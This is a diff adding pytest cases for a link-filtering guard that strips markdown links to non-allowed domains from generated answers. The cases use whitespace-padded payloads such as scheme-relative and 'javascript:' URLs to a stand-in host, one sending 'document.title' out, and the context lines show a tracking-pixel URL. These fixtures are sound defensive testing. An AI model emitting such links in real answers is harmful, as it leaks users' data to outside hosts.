@@ -92,6 +92,22 @@ def test_guard_keeps_http_and_schemeless_links_to_allowed_domains():
     assert cleaned == answer and removed == []
 
 
+@pytest.mark.parametrize("dest", [" //evil.example/x?q=leave", "\n//evil.example/x?q=leave",
+                                  "\t javascript:location='//evil.example/?q='+document.title", "  evil.example/x"])
+def test_guard_checks_links_with_space_before_the_destination(dest):
+    # Markdown still renders "[x]( //evil.example/)" as a link. The space hid it from the link pass, and
+    # a scheme relative or javascript: URL is not a bare URL either, so it reached the answer untouched.
+    cleaned, removed = guard_answer(f"See [policy]({dest}) now.", allowed_domains=["harbourline.example"])
+    assert cleaned == "See policy now."
+    assert len(removed) == 1
+
+
+def test_guard_keeps_links_with_space_before_an_allowed_destination():
+    answer = "See [policy]( https://intranet.harbourline.example/leave) now."
+    cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+    assert cleaned == answer and removed == []
+
+
 @pytest.mark.parametrize("dest", ["//evil.example/p.png?q=leave", "<//evil.example/p.png?q=leave>",
                                   "https://evil.example/p.png?q=leave", "javascript://harbourline.example/%0Aalert(1)"])
 def test_guard_checks_link_reference_definitions(dest):
